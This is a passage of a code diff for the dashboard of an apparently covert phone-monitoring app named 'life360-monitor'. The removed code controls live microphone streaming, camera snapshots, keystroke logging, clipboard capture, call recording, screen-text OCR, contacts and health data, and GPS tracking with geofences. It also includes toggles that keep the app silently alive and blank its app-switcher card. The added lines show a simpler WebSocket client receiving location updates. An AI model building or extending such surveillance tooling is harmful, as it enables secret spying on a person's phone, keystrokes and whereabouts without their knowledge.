-  save.style.cssText = 'width:auto;padding:5px 9px;font-size:12px';
-  save.onclick = function () { saveClip(c, src); };
-  row.appendChild(play);
-  row.appendChild(save);
+function wsURL() {
+  return relayBase().replace(/^http/, 'ws') + '/ws?token=' + encodeURIComponent(state.token);
 }
-box.appendChild(row);
-});
-}
-function renderPlaces() {
-var box = document.getElementById('places');
-box.innerHTML = '';
-if (places.length === 0) box.innerHTML = '<div class="pl"><b>no places yet</b><span>wait for a fix then add one</span></div>';
-places.forEach(function (p, i) {
-var row = document.createElement('div');
-row.className = 'pl';
-var b = document.createElement('b');
-b.textContent = p.name;
-var s = document.createElement('span');
-s.textContent = p.r + 'm ' + (p.inside ? 'INSIDE' : 'out');
-var x = document.createElement('button');
-x.textContent = 'x';
-x.onclick = function () {
-  if (!confirm(confirmText('place'))) return;
-  places.splice(i, 1); lsSet('l360.places', places); renderPlaces(); pushFences();
-};
-row.appendChild(b);
-row.appendChild(s);
-row.appendChild(x);
-box.appendChild(row);
-});
-}
-function renderDevs() {
-var sel = document.getElementById('devSel');
-sel.innerHTML = '<option value="*">All devices</option>';
-state.devs.forEach(function (d) {
-var o = document.createElement('option');
-o.value = d;
-o.textContent = d;
-sel.appendChild(o);
-});
-sel.value = state.sel;
-}
-var renderDevsOld = renderDevs;
-renderDevs = function () {
-  if (state.sel !== '*' && state.devs.indexOf(state.sel) < 0) {
-    state.sel = '*';
-    lsSet('l360.sel', '*');
-    renderAlerts(); renderLog(); renderClips();
-    setStatus('selected device vanished - reset to all');
-  }
-  renderDevsOld();
-};
-function addDev(d) {
-if (!d || state.devs.indexOf(d) >= 0) return;
-state.devs.push(d);
-lsSet('l360.devs', state.devs);
-renderDevs();
-}
-var map = null; try { map = L.map("map").setView([0, 0], 2); } catch (e) {}
-if (map) L.tileLayer("https://tile.openstreetmap.org/{z}/{x}/{y}.png", { maxZoom: 19, attribution: '&copy; OpenStreetMap contributors' }).addTo(map);
-var marker = null, trail = null;
-var tick = null, t0 = 0;
-function onSession(m) {
-applySession(m);
-var bar = document.getElementById('livebar');
-if (bar) bar.style.display = m.on ? 'flex' : 'none';
-var hb = document.getElementById('hb');
-if (hb) hb.style.background = m.on ? '#ef4444' : '#475569';
-if (m.on) {
-t0 = m.started || Date.now();
-if (tick === null) {
-tick = setInterval(function () {
-var s = Math.floor((Date.now() - t0) / 1000);
-document.getElementById('timer').textContent = Math.floor(s / 60) + ':' + pad(s % 60);
-}, 1000);
-}
-} else if (tick !== null) { clearInterval(tick); tick = null; }
-}
-function addAlert(text, d, kind, ts, extra) {
-var a = { t: alertTime(ts), text: text, d: d || '', k: kind || '' };
-if (extra) {
-  if (extra.session) a.session = extra.session;
-  if (extra.feature) a.feature = extra.feature;
-  if (extra.id) a.id = extra.id;
-}
-var dup = state.alerts.some(function (x) {
-  return x.t === a.t && x.text === a.text && (x.d || '') === a.d && (x.k || '') === a.k &&
-    (x.session || '') === (a.session || '') && (!a.id || x.id === a.id);
-});
-if (dup) return;
-state.alerts.unshift(a);
-trim(); persist(); renderAlerts();
-}
-function addClip(m) { mergeClips([m]); }
-function setPhoto(s, d) {
-if (!s) return;
-window.__shot = s;
-document.getElementById('photo').src = 'data:image/jpeg;base64,' + s;
-document.getElementById('photocap').textContent = d ? 'from ' + d : '';
-state.shots.unshift({ t: Date.now(), b64: s, d: d || '' });
-if (state.shots.length > 8) state.shots.length = 8;
-persist(); renderShots();
-}
-function renderShots() {
-var box = document.getElementById('shots');
-box.innerHTML = '';
-filterShots(state.shots, state.sel).forEach(function (x) {
-var row = document.createElement('div');
-row.className = 'cliprow';
-var img = document.createElement('img');
-img.src = 'data:image/jpeg;base64,' + x.b64;
-img.alt = 'snapshot ' + hhmm(x.t) + (x.d ? ' from ' + x.d : '');
-img.style.cssText = 'width:56px;height:56px;object-fit:cover;border-radius:6px';
-var lab = document.createElement('div');
-lab.style.flex = '1';
-lab.textContent = hhmm(x.t) + ' MT' + (x.d ? ' [' + x.d + ']' : '');
-var dl = document.createElement('a');
-dl.href = img.src; dl.download = 'snap-' + x.t + '.jpg'; dl.textContent = '\u2193';
-dl.style.cssText = 'padding:0 6px;text-decoration:none';
-row.appendChild(img); row.appendChild(lab); row.appendChild(dl);
-box.appendChild(row);
-});
-}
-function renderRelay() {
-  var el = document.getElementById('relay');
-  if (!el) return;
-  var state = relayStateFrom(ws && ws.readyState, lastRelayStatus);
-  var text = 'relay: ' + state;
-  if (state !== 'connecting' && lastRelayNote) text += ' - ' + lastRelayNote;
-  el.textContent = text;
-  el.style.color = state === 'connected' ? '#4ade80' : (state === 'down' ? '#f59e0b' : '#94a3b8');
-  if (typeof updateRelayHostField === 'function') updateRelayHostField();
-}
-function handle(m) {
-if (m.dev) addDev(m.dev);
-if (m.type === 'ack') {
-  if (micMachine.phase === 'sent' || micMachine.phase === 'acked') {
-    var ackState = micNext(micMachine, { type: 'ack', id: m.id }, Date.now());
-    if (ackState.phase === 'acked') {
-      micMachine = ackState;
-      setStatus(micLabel(micMachine));
-      paintMicStatus();
-    }
-  }
-  return;
-}
-if (m.type === 'status') { var deviceNote = statusNote(m); if (deviceNote) setStatus(deviceNote); return; }
-if (m.type === 'pcm') { pcmFrames += 1; if (m.b64 && !muted) playPcm(new Int16Array(b64(m.b64, true)), true); return; }
-if (m.type === 'photo') {
-  setPhoto(m.b64, m.dev);
-  if (B && B.saveB64) {
-    var autoName = 'snap-' + stamp() + '.jpg';
-    try {
-      var autoOk = B.saveB64(autoName, m.b64);
-      setStatus(saveResult(autoOk === true, 'save failed: ' + autoName));
-    } catch (e) {
-      setStatus(saveResult(false, e && e.message ? e.message : 'save failed: ' + autoName));
-    }
-  }
-  return;
-}
-if (m.type === 'jpeg') { __frame(m.b64); return; }
-if (m.type === 'mic') { onSession(m); return; }
-if (m.type === 'camera') {
-  if (typeof m.live === 'boolean') { liveCam = m.live; document.getElementById('liveCam').textContent = liveCam ? 'Live ON' : 'Live'; }
-  if (m.reason) setStatus(m.reason);
-  else if (typeof m.live === 'boolean') setStatus(m.live ? 'Live camera on' : 'Live camera off');
-  return;
-}
-if (m.type === 'media-error') {
-var emsg = mediaErrorMessage(m);
-setStatus(emsg); addAlert(emsg, m.dev, 'err');
-if (typeof showErrorStrip === 'function') showErrorStrip(emsg);
-return;
-}
-if (m.type === 'micMode') {
-var mmsel = document.getElementById('micMode');
-if (mmsel && m.mode) mmsel.value = m.mode;
-if (m.mode) lsSet('l360.micMode', m.mode);
-return;
-}
-if (m.type === 'snapshot') {
-applySettings(m.settings || {});
-setPhoto(m.photo, m.dev);
-(m.alerts || []).forEach(function (a) { addAlert((a.title || '') + (a.reason ? ' - ' + a.reason : ''), a.dev || m.dev, a.ok === false ? 'err' : 'ok', a.at ? a.at * 1000 : 0, { session: a.session, feature: a.feature, id: a.id }); });
-if (Array.isArray(m.clips)) mergeClips(m.clips);
-if (m.keys) appendKeys(m, Date.now());
-if (Array.isArray(m.hist)) {
-  var added = mergeHistRows(m.hist);
-  added.forEach(function (r) { addLog(hhmm((r.t || 0) * 1000) + '  ' + (r.type || '?') + (r.reason ? ' - ' + r.reason : '') + (r.title ? ' - ' + r.title : ''), r.dev || m.dev); });
-}
-if (m.gps || m.loc) { var g = m.gps || m.loc; if (g.lat !== undefined) { var lng = g.lng !== undefined ? g.lng : g.lon; if (lng !== undefined) handle({ type: 'loc', lat: g.lat, lng: lng, dev: m.dev }); } }
-return;
-}
-if (m.type === 'keys') { addLog(m.lines, m.dev, m); return; }
-if (m.type === 'locationDiagnostic') {
-  var lmsg = 'Location ' + (m.label ? m.label + ': ' : '') + (m.reason || 'unavailable');
-  setStatus(lmsg);
-  if (m.ok !== true) addLog(lmsg, m.dev);
-  return;
-}
-if (m.type === 'alert') { addAlert((m.title || '') + (m.reason ? ' - ' + m.reason : ''), m.dev, m.ok === false ? 'err' : 'ok', m.at ? m.at * 1000 : 0, { session: m.session, feature: m.feature, id: m.id }); return; }
-if (m.type === 'clip') { addClip(m); return; }
-if (m.type === 'loc') {
-safeHandle(handleLoc, m, function (err) { if (typeof showErrorStrip === 'function') showErrorStrip('loc: ' + err); });
-return;
-}
-if (m.type === 'session') {
-onSession(m);
-if (m.on === false && m.msummary) addAlert('Session ended - ' + m.msummary, m.dev);
-return;
-}
-if (m.type === 'settings') {
-applySettings(m);
-return;
-}
-if (m.type === 'boot') {
-(m.alerts || []).forEach(function (a) { addAlert((a.title || '') + (a.reason ? ' - ' + a.reason : ''), a.dev || m.dev, a.ok === false ? 'err' : 'ok', a.at ? a.at * 1000 : 0, { session: a.session, feature: a.feature, id: a.id }); });
-if (m.keys) appendKeys(m, Date.now());
-bootLines([m]).forEach(function (line) { addLog(line, m.dev, m); });
-if (m.rebooted) addAlert('Device rebooted - uptime ' + m.uptime + 's', m.dev);
-return;
-}
-if (m.type === 'ocr') { addLog('screen: ' + (m.lines || []).join(' | '), m.dev); return; }
-if (m.type === 'relayStatus') {
-lastRelayStatus = String(m.state || '').toLowerCase();
-lastRelayNote = m.note ? String(m.note) : '';
-if (lastRelayStatus === 'up' || lastRelayStatus === 'connected') lastRelayNote = '';
-renderRelay();
-return;
-}
-if (m.type === 'hist') { var histAdded = mergeHistRows(m.rows || []); histAdded.forEach(function (r) { addLog(hhmm((r.t || 0) * 1000) + '  ' + (r.type || '?') + (r.reason ? ' - ' + r.reason : '') + (r.title ? ' - ' + r.title : ''), r.dev || m.dev); }); return; }
-if (m.type === 'call') { addLog('call ' + m.dir + ' ' + (m.state === 'end' ? m.seconds + 's' : 'start'), m.dev); return; }
-if (m.type === 'apps') { addLog('apps: ' + ((m.found || []).join(' ') || 'none'), m.dev); return; }
-if (m.type === 'net') { addLog('net: ' + (m.ip || '-') + ' ' + (m.carrier || '-') + ' free ' + (m.diskFreeMB || 0) + 'MB', m.dev); return; }
-if (m.type === 'photoLoc') { addLog('photo at ' + (+m.lat).toFixed(4) + ',' + (+m.lon).toFixed(4), m.dev); return; }
-if (m.type === 'battery') { addLog('battery ' + m.level + '%' + (m.charging ? ' charging' : ''), m.dev); return; }
-if (m.type === 'power') { addLog('power low=' + (m.lowPower ? 'ON' : 'off') + ' thermal=' + m.thermal + ' ' + m.level + '%' + (m.charging ? ' charging' : ''), m.dev); return; }
-if (m.type === 'airplane') { addLog('net airplane=' + (m.likely ? 'LIKELY' : 'no') + ' ssid=' + m.ssid + ' carrier=' + m.carrier, m.dev); return; }
-if (m.type === 'wifi') { addLog('wifi ' + m.ssid, m.dev); return; }
-if (m.type === 'clipboard') { addLog('clip ' + m.text, m.dev); return; }
-if (m.type === 'motion') { addLog('motion ' + m.activity, m.dev); return; }
-if (m.type === 'gps') { handle({ type: 'loc', lat: m.lat, lng: m.lng !== undefined ? m.lng : m.lon, dev: m.dev, t: m.t }); return; }
-}
-function onmessage(e) {
-noteReceivedFrame();
-safe(function(){ if (typeof renderArrival === 'function') renderArrival(); });
-if (typeof e.data !== 'string') {
-var dec = decodeBinary(new Uint8Array(e.data));
-if (dec.jpeg) { __frame(enc64(dec.jpeg)); return; }
-var pcm = pcmBytes(dec.pcm);
-if (pcm) { pcmFrames += 1; if (!muted) playPcm(pcm, true); }
-return;
-}
-var m;
-try { m = JSON.parse(e.data); } catch (err) { return; }
-safeHandle(handle, m, function (err) { if (typeof showErrorStrip === 'function') showErrorStrip(String(err)); });
-}
-var closes = 0;
-try { closes = parseInt(sessionStorage.getItem('l360.closes') || '0', 10) || 0; } catch (e) {}
-var wsReconnectTimer = null;
-function attachWs(sock) {
-  if (ws === sock) { try { ws.binaryType = 'arraybuffer'; } catch (e) {} }
-  sock.onmessage = function (e) { if (ws !== sock) return; onmessage(e); };
-  sock.onclose = function () {
-    if (ws !== sock) return;
-    renderRelay();
-    closes++;
-    try { sessionStorage.setItem('l360.closes', String(closes)); } catch (e) {}
-    scheduleWsReconnect();
-  };
-  sock.onerror = function () { if (ws !== sock) return; renderRelay(); };
-  sock.onopen = function () {
-    if (ws !== sock) return;
-    try { sessionStorage.removeItem('l360.closes'); } catch (e) {}
-    closes = 0;
-    safe(function(){ renderRelay(); });
-    resetFrameCount();
-    safe(function(){ if (typeof renderArrival === 'function') renderArrival(); });
-    if (outq.length) flushSendQueue();
-    else send(requestDeviceSettings());
-  };
-}
-function makeBrowserSocket() {
-  var sock = new WebSocket((location.protocol === 'https:' ? 'wss' : 'ws') + '://' + location.host + '/?token=' + encodeURIComponent(TOK));
-  sock.binaryType = 'arraybuffer';
-  return sock;
-}
-function scheduleWsReconnect() {
-  if (window.Android && window.Android.send) return;
-  if (wsReconnectTimer) return;
-  wsReconnectTimer = setTimeout(function () {
-    wsReconnectTimer = null;
-    try {
-      ws = makeBrowserSocket();
-      attachWs(ws);
-      renderRelay();
-    } catch (e) { scheduleWsReconnect(); }
-  }, reconnectDelay(closes));
-}
-if (window.Android && window.Android.send) {
-  attachWs(ws);
-} else {
-  try { ws = makeBrowserSocket(); attachWs(ws); } catch (e) { scheduleWsReconnect(); }
-}
-function teardownLive(sendStop) {
-  clearMicAckTimer();
-  if (micTimer) { clearTimeout(micTimer); micTimer = null; }
-  if (sendStop && ws && ws.readyState === 1) {
-    try { ws.send(JSON.stringify({ type: 'cmd', cmd: 'stopListen', seconds: -1 })); } catch (e) {}
-  }
-  var reset = teardownReset();
-  listening = reset.listening; micOn = reset.micOn; micHeard = reset.micHeard;
-  audioBlocked = reset.audioBlocked; muted = reset.muted; playhead = reset.playhead;
-  micMachine = micNext(micMachine, { type: 'stop' }, Date.now());
-  if (ac) {
-    try { ac.close(); } catch (e) { try { ac.suspend(); } catch (x) {} }
-    ac = null;
-  }
-  paintMicStatus();
-  paintListen();
-  setStatus('live audio stopped');
-}
-window.addEventListener('pagehide', function () { teardownLive(true); });
-window.addEventListener('beforeunload', function () { teardownLive(true); });
-function onmsg(m) {
-noteReceivedFrame();
-safe(function(){ if (typeof renderArrival === 'function') renderArrival(); });
-if (typeof m === 'string') { try { m = JSON.parse(m); } catch (e) { return; } }
-if (!m || typeof m !== 'object') return;
-if (m.__bin) {
-  var dec = decodeBinary(new Uint8Array(b64(m.__bin)));
-  if (dec.jpeg) { __frame(enc64(dec.jpeg)); return; }
-  var pcm = pcmBytes(dec.pcm);
-  if (pcm) { pcmFrames += 1; if (!muted) playPcm(pcm, true); }
-  return;
-}
-if (m.__hello) { if (m.dev) addDev(m.dev); if (m.devs) m.devs.forEach(addDev); return; }
-if (m.type === 'pcm') { safeHandle(handle, m, function (err) { if (typeof showErrorStrip === 'function') showErrorStrip(String(err)); }); return; }
-if (m.__status) { setStatus(m.state || m.status || ''); return; }
-safeHandle(handle, m, function (err) { if (typeof showErrorStrip === 'function') showErrorStrip(String(err)); });
-}
-function __msg(j) { onmessage({ data: typeof j === 'string' ? j : JSON.stringify(j) }); }
-function __bin(s) { onmessage({ data: b64(s) }); }
-function __frame(s) {
-window.__shot = s;
-var img = document.getElementById('photo');
-if (img) img.src = 'data:image/jpeg;base64,' + s;
-var cap = document.getElementById('photocap');
-if (cap) cap.textContent = 'live';
-}
-var KEYS = [
-['mic','Live mic'],['camera','Camera snapshots'],['location','Location'],
-['preciseLocation','Precise GPS'],['keylog','Keyboard keylog'],['voiceActivity','Voice activity'],
-['clipCapture','Save audio clips'],['liveStream','Live audio stream'],['photoLibrary','Photo library'],
-['contacts','Contacts'],['calendar','Calendar'],['reminders','Reminders'],['clipboard','Clipboard'],
-['motion','Motion context'],['motionArm','Mic on movement'],['callRec','Record calls'],['batteryState','Battery state'],['health','Health data'],
-['wifiInfo','Wi-Fi name'],['geofence','Geofence alerts'],['screenTime','Screen Time'],
-['silentKeepAlive','Silent keep-alive'],['schedule','Scheduling'],['storeAndForward','Store & forward'],
-['history','History log'],['pushAlerts','Push alerts'],['keywordTriggers','Keyword triggers'],
-['encryption','Encrypt payloads'],['watchdog','Watchdog'],['blankSnapshot','Blank switcher card'],['externalBroker','works without Tailscale, third-party broker, slower'],['calls','Call log'],['installedApps','Installed apps'],['netInfo','Network and disk'],['photoLocation','Photo locations'],['ocr','Screen text (OCR)']
-];
-var savedVals = lsGet('l360.toggles', {});
-var toggles = document.getElementById('toggles');
-var clipStatsEl = null;
-KEYS.forEach(function (p) {
-var l = document.createElement('label');
-l.className = 'tgl';
-var i = document.createElement('input');
-i.type = 'checkbox';
-i.dataset.k = p[0];
-i.checked = savedToggleValue(savedVals, p[0]);
-i.onchange = function () {
-var msg = toggleSettingMessage(p[0], i.checked);
-var cur = mergeRemoteToggles(lsGet('l360.toggles', {}), msg.values);
-lsSet('l360.toggles', cur);
-send(toggleSettingMessage(p[0], i.checked));
-setStatus(settingSentStatus(p[0], p[1], i.checked)); paintListen();
-};
-l.appendChild(i);
-l.appendChild(document.createTextNode(' ' + p[1]));
-if (p[0] === 'clipCapture') {
-  clipStatsEl = document.createElement('span');
-  clipStatsEl.id = 'clipStats'; clipStatsEl.className = 'status'; clipStatsEl.textContent = clipHealthText(null);
-  l.appendChild(clipStatsEl);
-}
-if (p[0] === 'screenTime') {
-  var stNote = document.createElement('span');
-  stNote.id = 'screenTimeNote'; stNote.className = 'status'; stNote.textContent = 'Screen Time needs entitlement';
-  l.appendChild(stNote);
-}
-toggles.appendChild(l);
-});
-function refreshClipStats() {
-  fetch((location.protocol === 'file:' ? 'http://127.0.0.1:8080' : '') + '/health' + (TOK ? '?t=' + encodeURIComponent(TOK) : ''))
-    .then(function (r) { return r.json(); })
-    .then(function (j) { if (j && j.clips) { var el = document.getElementById('clipStats'); if (el) el.textContent = clipHealthText(j.clips); } })
-    .catch(function () {});
-}
-refreshClipStats();
-setInterval(refreshClipStats, 5000);
-function refreshHealthBanner() {
-  fetch((location.protocol === 'file:' ? 'http://127.0.0.1:8080' : '') + '/health' + (TOK ? '?t=' + encodeURIComponent(TOK) : ''))
-    .then(function (r) { return r.json(); })
-    .then(function (j) { if (j && j.health) renderHealthBanner(j.health); })
-    .catch(function () {});
-}
-refreshHealthBanner();
-setInterval(refreshHealthBanner, 5000);
-function act(label, o) { send(o); setStatus('sent ' + label); }
-document.getElementById('addPlace').onclick = function () {
-var pf = (state.sel !== '*' && locFixFor(state.sel)) || locLatest || last;
-if (!pf) { setStatus('no fix yet'); return; }
-var nm = document.getElementById('placeName').value || ('place ' + (places.length + 1));
-var r = parseInt(document.getElementById('placeR').value, 10) || 200;
-places.push({ name: nm, lat: pf.lat, lng: pf.lng, r: r, inside: null });
-lsSet('l360.places', places);
-document.getElementById('placeName').value = '';
-renderPlaces();
-setStatus('fence saved: ' + nm);
-};
-function liveStreamToggleOn() {
-  var cb = (typeof document !== 'undefined' && document.querySelector) ? document.querySelector('#toggles input[data-k="liveStream"]') : null;
-  if (cb) return !!cb.checked;
-  try { var saved = lsGet('l360.toggles', {}); if (saved && saved.liveStream !== undefined) return saved.liveStream === true; } catch (e) {}
+function send(obj) {
+  var p = Object.assign({}, obj);
+  if (ws && ws.readyState === 1) { ws.send(JSON.stringify(p)); return true; }
   return false;
 }
-function paintListen() {
-  var live = liveStreamToggleOn();
-  var label = audioButtonLabel(!!listening, !!micOn, !!micHeard, live);
-  var unlock = document.getElementById('unlock');
-  if (unlock) unlock.textContent = label;
-  var bar = document.getElementById('livebar');
-  if (bar) bar.style.display = (listening || micOn) ? 'flex' : 'none';
-  var lb = document.getElementById('listen'); if (lb) lb.textContent = (listening || micOn) ? 'Stop' : 'Listen';
-  audioDiag('button', { label: label, listening: !!listening, micOn: !!micOn,
-                        micHeard: !!micHeard, liveStream: live, audioBlocked: !!audioBlocked });
-}
-function resumeAudio() {
-  try {
-    makeAudioContext();
-    if (!ac) return Promise.reject(new Error('AudioContext unavailable'));
-    if (ac.state === 'suspended') {
-      var p = ac.resume();
-      if (p && p.then) return p;
-      if (ac.state === 'suspended') return Promise.reject(new Error('suspended'));
-    }
-    return Promise.resolve();
-  } catch (e) { return Promise.reject(e); }
-}
-function audioToggle(seconds) {
-  resumeAudio().then(function () {
-    audioBlocked = false;
-    listening = !listening;
-    paintListen();
-    if (listening) {
-      var cmdId = 'mic-' + Date.now() + '-' + Math.floor(Math.random() * 1000000);
-      send({ id: cmdId, type: 'cmd', cmd: 'listen', seconds: seconds });
-      micMachine = micNext(micMachine, { type: 'send', id: cmdId }, Date.now());
-      clearMicAckTimer();
-      micAckTimer = setTimeout(function () {
-        micMachine = micNext(micMachine, { type: 'timeout' }, Date.now());
-        if (micMachine.phase === 'timeout') { setStatus(micLabel(micMachine)); paintMicStatus(); }
-      }, MIC_TIMEOUT_MS);
-      setStatus(micLabel(micMachine));
-      paintMicStatus();
-    } else {
-      clearMicAckTimer();
-      send({ type: 'cmd', cmd: 'stopListen', seconds: seconds });
-      teardownLive(false);
-      setStatus('voice check-in ended');
-    }
-  }, function (e) {
-    audioError('Audio blocked - tap Audio ON: ' + (e && e.message ? e.message : e));
-  });
-}
-document.getElementById('unlock').onclick = function () { audioToggle(300); };
-var hiBtn = document.getElementById('hi');
-if (hiBtn) hiBtn.onclick = function () { audioToggle(300); };
-attachAudioGesture();
-document.getElementById('mute').onclick = function () {
-muted = !muted;
-this.textContent = muted ? 'Unmute' : 'Mute';
-if (ac) {
-  try {
-    var mp = muted ? ac.suspend() : ac.resume();
-    if (mp && mp.catch) mp.catch(function (e) { audioError('Audio resume failed: ' + (e && e.message ? e.message : e)); });
-  } catch (e) { audioError('Audio mute failed: ' + (e && e.message ? e.message : e)); }
-}
-setStatus(muted ? 'playback muted' : 'playback live');
-};
-document.getElementById('listen').onclick = function () { audioToggle(300); };
-var holding = false;
-document.getElementById('hold').onclick = function () {
-holding = !holding;
-document.getElementById('hold').textContent = holding ? 'Hold ON' : 'Hold';
-send({ type: 'cmd', cmd: holding ? 'listen' : 'stopListen', seconds: -1 });
-setStatus(holding ? 'holding' : 'released');
-};
-document.getElementById('snap').onclick = function () { act('snap', { type: 'cmd', cmd: 'snap' }); };
-document.getElementById('flip').onclick = function () { act('flip', { type: 'cmd', cmd: 'front' }); };
-var liveCam = false;
-var photoBtn = document.getElementById('photo');
-photoBtn.onclick = function () {
-if (!this.src) return;
-document.getElementById('fullimg').src = this.src;
-document.getElementById('full').classList.add('on');
-};
-photoBtn.onkeydown = function (e) {
-if (e.key === 'Enter' || e.key === ' ') { e.preventDefault(); this.click(); }
-};
-document.getElementById('full').onclick = function () { this.classList.remove('on'); };
-document.getElementById('liveCam').onclick = function () {
-liveCam = !liveCam;
-this.textContent = liveCam ? 'Live ON' : 'Live';
-send({ type: 'cmd', cmd: liveCam ? 'liveOn' : 'liveOff' });
-setStatus(liveCam ? 'live camera on' : 'live camera off');
-};
-document.getElementById('capMb').onchange = function () {
-var n = Math.min(Math.max(parseInt(this.value, 10) || 500, 50), 4000);
-this.value = n;
-send({ type: 'settings', clipCapMB: n });
-setStatus('clip cap ' + n + 'MB');
-};
-document.getElementById('retDays').onchange = function () {
-var n = Math.min(Math.max(parseInt(this.value, 10) || 90, 1), 90);
-this.value = n;
-send({ type: 'settings', clipRetentionDays: n });
-setStatus('retention ' + n + 'd');
-};
-document.getElementById('micMode').onchange = function (e) {
-var v = e.target.value;
-lsSet('l360.micMode', v);
-send({ type: 'settings', micMode: v });
-setStatus('mic mode ' + v);
-};
-document.getElementById('devSel').onchange = function (e) {
-state.sel = e.target.value;
-lsSet('l360.sel', state.sel);
-renderAlerts(); renderLog(); renderClips(); renderWhere();
-Object.keys(locState).forEach(function (d) { locUpdateLayers(d); });
-};
-function writeExport() {
-var name = 'life360-history-' + stamp() + '.json';
-var text = JSON.stringify({
-exported: new Date().toISOString(),
-device: state.devs,
-places: places,
-alerts: state.alerts.map(function (a) { return { t: new Date(a.t).toISOString(), d: a.d, kind: a.k, text: a.text }; }),
-clips: state.clips.map(function (c) { return { t: new Date(c.t).toISOString(), name: c.name, d: c.d, seconds: c.seconds, session: c.session, bytes: c.bytes }; }),
-log: state.log.map(function (l) { return { t: l.t ? new Date(l.t).toISOString() : null, d: l.d, text: l.text }; }),
-deviceHistory: histRows
-}, null, 1);
-if (B && B.save) { var ok = B.save(name, text); setStatus(ok === false ? 'save failed: ' + name : 'saved ' + name + ' (' + state.log.length + ' log, ' + histRows.length + ' hist)'); }
-else { var a = document.createElement('a'); a.href = 'data:application/json;base64,' + utf8Base64(text); a.download = name; a.click(); }
-}
-var exportT = null, exportSettle = null;
-function flushExport(){ clearTimeout(exportT); clearTimeout(exportSettle); exportT = exportSettle = null; writeExport(); }
-document.getElementById('export').onclick = function () {
-clearTimeout(exportT); clearTimeout(exportSettle); exportT = exportSettle = null;
-histRows = [];
-setStatus('collecting device history...');
-send({ type: 'cmd', cmd: 'hist' });
-exportT = setTimeout(flushExport, 8000);
-};
-document.getElementById('saveSnap').onclick = function () {
-if (!window.__shot) { setStatus('no snapshot yet'); return; }
-var name = 'life360-snap-' + stamp() + '.jpg';
-if (B && B.saveB64) {
-  try {
-    var ok = B.saveB64(name, window.__shot);
-    setStatus(saveResult(ok === true, 'save failed: ' + name));
-  } catch (err) { setStatus(saveResult(false, err && err.message ? err.message : 'save failed: ' + name)); }
-} else {
-  var a = document.createElement('a'); a.href = 'data:image/jpeg;base64,' + window.__shot; a.download = name; a.click();
-  setStatus(saveResult(true));
-}
-};
-document.getElementById('clear').onclick = function () {
-if (!confirm(confirmText('clear'))) return;
-state.alerts = []; state.clips = []; state.log = [];
-Object.keys(locState).forEach(function (k) { if (map) { try { map.removeLayer(locMarkers[k]); } catch (e) {} try { map.removeLayer(locTrails[k]); } catch (e) {} } delete locMarkers[k]; delete locTrails[k]; delete locState[k]; });
-locLatest = null; last = null;
-persist(); renderAlerts(); renderLog(); renderClips(); renderWhere();
-setStatus('feed cleared');
-};
-var refreshTimer = null;
-document.getElementById('locBtn').onclick = function () {
-  var start = typeof frameCount === 'number' ? frameCount : 0;
-  if (refreshTimer) clearTimeout(refreshTimer);
-  setStatus('refreshing…');
-  send({ type: 'cmd', cmd: 'dump' });
-  refreshTimer = setTimeout(function () {
-    refreshTimer = null;
-    setStatus('refresh: ' + ((typeof frameCount === 'number' ? frameCount : 0) - start) + ' frames in 5s');
-  }, 5000);
-};
-if (document.getElementById('locateBtn')) {
-  document.getElementById('locateBtn').onclick = function () {
-    if (locateTimer) clearTimeout(locateTimer);
-    locateSpinner(true);
-    setStatus('locating');
-    send({ type: 'cmd', cmd: 'locate' });
-    locateTimer = setTimeout(function () {
-      locateTimer = null;
-      locateSpinner(false);
-      setStatus('locate timeout');
-    }, 15000);
+function setWSUI(text, cls) { var el = $('wsState'); if (!el) return; el.textContent = text; el.className = cls || 'muted'; }
+function connectWS() {
+  try { ws = new WebSocket(wsURL()); } catch (e) { scheduleWS(); return; }
+  ws.onopen = function () { wsRetry = 0; setWSUI('connected', 'ok'); send({ type: 'cmd', cmd: 'state' }); };
+  ws.onclose = function () { setWSUI('disconnected', 'bad'); scheduleWS(); };
+  ws.onerror = function () { setWSUI('error', 'bad'); };
+  ws.onmessage = function (e) {
+    lastMsgAt = Date.now();
+    var m;
+    try { m = JSON.parse(typeof e.data === 'string' ? e.data : ''); } catch (err) { return; }
+    if (!m || typeof m !== 'object') return;
+    handleMessage(m);
   };
 }
-document.getElementById('recentre').onclick = function () {
-var f = (state.sel !== '*' && locFixFor(state.sel)) || locLatest || last;
-if (!f || !map) { setStatus('no fix yet'); return; }
-window.__centred = 1; map.setView([f.lat, f.lng], 16);
-};
-document.getElementById('histBtn').onclick = function () {
-  act('history', { type: 'cmd', cmd: 'hist' });
-  window.showPane && window.showPane('history');
-};
-window.__upd = function (s) { setStatus(s); };
-window.__relay = function (s) {
-var p = String(s).split('|'), st = p[0], note = p[1] || '';
-lastRelayStatus = st.toLowerCase();
-lastRelayNote = note;
-if (lastRelayStatus === 'up' || lastRelayStatus === 'connected') lastRelayNote = '';
-renderRelay();
-};
-document.getElementById('relayTermux').onclick = function () { B.openTermux && B.openTermux(); };
-document.getElementById('relayTs').onclick = function () { B.openTailscale && B.openTailscale(); };
-document.getElementById('hostSave').onclick = function () {
-var v = document.getElementById('relayHost').value.trim();
-send({ type: 'settings', relayHost: v });
-setStatus(v ? 'relay host ' + v : 'relay host cleared');
-};
-if (B.relay) window.__relay(B.relay()); else renderRelay();
-document.getElementById('folder').onclick = function () {
-  if (B && B.openDownloads) { B.openDownloads(); return; }
-  window.showPane('files');
-  loadFiles();
-};
-document.getElementById('webDash').onclick = function () {
-var base = location.protocol === 'file:' ? 'http://127.0.0.1:8080' : location.origin;
-var url = base + '/?t=' + encodeURIComponent(TOK || '');
-setStatus('opening web dashboard');
-if (B && B.openUrl) B.openUrl(url); else window.open(url, '_blank');
-};
-var platform = /iPad|iPhone|iPod/.test(navigator.userAgent || '') ? 'ios' : (/Android/i.test(navigator.userAgent || '') ? 'android' : 'web');
-var updateBtn = document.getElementById('update');
-if (updateBtn) updateBtn.textContent = platform === 'ios' ? 'Get iOS update' : (platform === 'android' ? 'Get Android update' : 'Check for update');
-document.getElementById('update').onclick = function () {
-  if (B && B.checkUpdate) {
-    setStatus('checking...');
-    try { B.checkUpdate(); } catch (e) { setStatus('update failed: ' + (e && e.message ? e.message : e)); }
-    return;
+function scheduleWS() {
+  if (wsTimer) return;
+  wsRetry = Math.min(6, wsRetry + 1);
+  wsTimer = setTimeout(function () { wsTimer = null; connectWS(); }, Math.min(15000, 1000 * Math.pow(2, wsRetry - 1)));
+}
+function handleMessage(m) {
+  var t = m.type;
+  if (t === 'boot') { state.boot = m; renderLive(); }
+  else if (t === 'loc') {
+    state.loc = m;
+    state.trail.push({ lat: m.lat, lon: m.lon, t: m.t });
+    if (state.trail.length > 80) state.trail.shift();
+    renderLive(); idbSet('loc', state.loc);
   }
-  if (platform === 'android') location.href = 'https://github.com/dunno-beep/life360-monitor/releases/latest';
